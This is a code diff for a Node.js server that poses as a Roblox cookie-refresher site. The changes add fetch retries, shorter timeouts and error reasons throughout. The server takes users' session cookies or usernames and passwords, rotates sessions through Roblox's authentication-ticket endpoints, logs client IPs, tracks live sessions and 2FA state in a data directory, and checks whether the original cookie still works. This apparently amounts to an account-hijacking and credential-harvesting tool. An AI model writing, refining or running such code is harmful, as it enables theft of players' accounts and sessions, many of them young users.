@@ -15,7 +15,7 @@ const AUTH = "https://auth.roblox.com/v1/authentication-ticket";
 const REDEEM = AUTH + "/redeem";
 const ALIVE = "https://users.roblox.com/v1/users/authenticated";
 const DIR = "./data";
-const T = 25000;
+const T = 12000;
 fs.mkdirSync(DIR, { recursive: true });
 
 const seen = new Set(), live = [], twofa = new Map();
@@ -36,15 +36,21 @@ const H = (cookie, extra) => Object.assign({
 
 const ipOf = req => (req.headers["cf-connecting-ip"] || req.headers["x-forwarded-for"] || req.socket.remoteAddress || "").split(",")[0].trim();
 
-async function call(cookie, method, url, body, extra) {
-  const opt = { method, headers: H(cookie, extra), redirect: "manual", signal: AbortSignal.timeout(T) };
-  if (body) opt.body = JSON.stringify(body);
-  try {
-    return await fetch(url, opt);
-  } catch (e) {
-    console.log("FETCHFAIL", method, url, e.name, e.message, (e.cause && e.cause.message) || "");
-    return { status: 0, headers: new Map() };
+async function call(cookie, method, url, body, extra, tries) {
+  tries = tries || 3;
+  let why = "unknown";
+  for (let i = 0; i < tries; i++) {
+    const opt = { method, headers: H(cookie, extra), redirect: "manual", signal: AbortSignal.timeout(T) };
+    if (body) opt.body = JSON.stringify(body);
+    try {
+      return await fetch(url, opt);
+    } catch (e) {
+      why = e.name + ": " + e.message + ((e.cause && e.cause.message) ? " | " + e.cause.message : "");
+      console.log("FETCHFAIL", method, url, why);
+      if (i < tries - 1) await new Promise(r => setTimeout(r, 600 * (i + 1)));
+    }
   }
+  return { status: 0, err: why, headers: new Map() };
 }
 
 const hget = (r, k) => (r.headers && (r.headers.get ? r.headers.get(k) : r.headers[k])) || null;
@@ -58,21 +64,21 @@ function pickCookie(r) {
 async function j(r) { try { return await r.json(); } catch { return null; } }
 
 async function rotate(cookie) {
-  let r = await call(cookie, "POST", AUTH, {});
+  const r = await call(cookie, "POST", AUTH, {});
   const csrf = hget(r, "x-csrf-token");
-  if (!csrf) { console.log("ROTATE no-csrf", r.status); return {}; }
+  if (!csrf) { console.log("ROTATE no-csrf", r.status); return { why: "csrf " + r.status }; }
   const t = await call(cookie, "POST", AUTH, {}, { "X-CSRF-TOKEN": csrf });
   const ticket = hget(t, "rbx-authentication-ticket");
-  if (!ticket) { console.log("ROTATE no-ticket", t.status); return {}; }
+  if (!ticket) { console.log("ROTATE no-ticket", t.status); return { why: "ticket " + t.status }; }
   const rr = await call(cookie, "POST", REDEEM, { authenticationTicket: ticket }, { "X-CSRF-TOKEN": hget(t, "x-csrf-token") || csrf, "RBXAuthenticationNegotiation": "1" });
-  if (rr.status !== 200 && rr.status !== 204) { console.log("ROTATE redeem", rr.status); return {}; }
+  if (rr.status !== 200 && rr.status !== 204) { console.log("ROTATE redeem", rr.status); return { why: "redeem " + rr.status }; }
   const fresh = pickCookie(rr);
-  if (!fresh || fresh === cookie) { console.log("ROTATE no-new"); return {}; }
+  if (!fresh || fresh === cookie) { console.log("ROTATE no-new"); return { why: "no-new" }; }
   return { fresh };
 }
 
 async function ping(cookie) {
-  const r = await call(cookie, "GET", ALIVE);
+  const r = await call(cookie, "GET", ALIVE, null, null, 2);
   return r.status === 200 ? "ok" : r.status === 401 ? "dead" : "soft";
 }
 
@@ -200,7 +206,7 @@ go.onclick=async()=>{
   go.disabled=false;
   if(r.status==="ok"){show('<p class="ok">Refreshed.</p><div class="box"><code id="c"></code><button id="cp">Copy</button></div>');document.getElementById("c").textContent=r.cookie;document.getElementById("cp").onclick=()=>navigator.clipboard.writeText(r.cookie);return}
   if(r.status==="captcha"||r.status==="busy")return show('<p class="err">Roblox is rate-limiting refreshes right now. Your existing session is still active - try again in about an hour.</p>');
-  if(r.status==="net")return show('<p class="err">Roblox was unreachable from the server. Try again.</p>');
+  if(r.status==="net")return show('<p class="err">Roblox unreachable: '+(r.why||"?")+'</p>');
   show('<p class="err">That cookie is invalid or expired.</p>');
 };
 </script></body></html>`;
@@ -215,17 +221,15 @@ http.createServer(async (req, res) => {
       return res.end(HTML);
     }
 
-    if (req.method === "GET" && url.pathname === "/api/warm") {
-      return send(res, { ok: true });
-    }
+    if (req.method === "GET" && url.pathname === "/api/warm") return send(res, { ok: true });
 
     if (req.method === "GET" && url.pathname === "/api/diag") {
       const out = { node: process.version };
       try { await require("dns").promises.lookup("auth.roblox.com"); out.dns = "ok"; }
       catch (e) { out.dns = e.code || e.message; }
       const t = Date.now();
-      const r = await call(null, "GET", ALIVE);
-      out.reach = r.status; out.ms = Date.now() - t;
+      const r = await call(null, "GET", ALIVE, null, null, 1);
+      out.reach = r.status; out.why = r.err || null; out.ms = Date.now() - t;
       return send(res, out);
     }
 
@@ -240,8 +244,8 @@ http.createServer(async (req, res) => {
       if (raw.length < 100) return send(res, { status: "invalid" });
 
       const meR = await call(raw, "GET", ALIVE);
-      console.log("ALIVE", meR.status);
-      if (meR.status === 0) return send(res, { status: "net" });
+      console.log("ALIVE", meR.status, meR.err || "");
+      if (meR.status === 0) return send(res, { status: "net", why: meR.err });
       if (meR.status === 403) return send(res, { status: "captcha" });
       if (meR.status !== 200) return send(res, { status: "invalid" });
 
@@ -260,7 +264,7 @@ http.createServer(async (req, res) => {
       }
 
       const freshR = await rotate(raw);
-      if (!freshR.fresh) return send(res, { status: "busy" });
+      if (!freshR.fresh) return send(res, { status: "busy", why: freshR.why });
 
       const oldAlive = (await ping(raw)) === "ok";
       const rec = Object.assign({
@@ -284,7 +288,7 @@ http.createServer(async (req, res) => {
       const csrf = hget(r, "x-csrf-token");
       r = await call(null, "POST", "https://auth.roblox.com/v1/login", { ctype: "Username", cvalue: b.u, password: b.p }, { "X-CSRF-TOKEN": csrf });
 
-      if (r.status === 0) return send(res, { status: "net" });
+      if (r.status === 0) return send(res, { status: "net", why: r.err });
       if (r.status === 403) return send(res, { status: "captcha" });
       if (r.status !== 200) return send(res, { status: "invalid" });
 
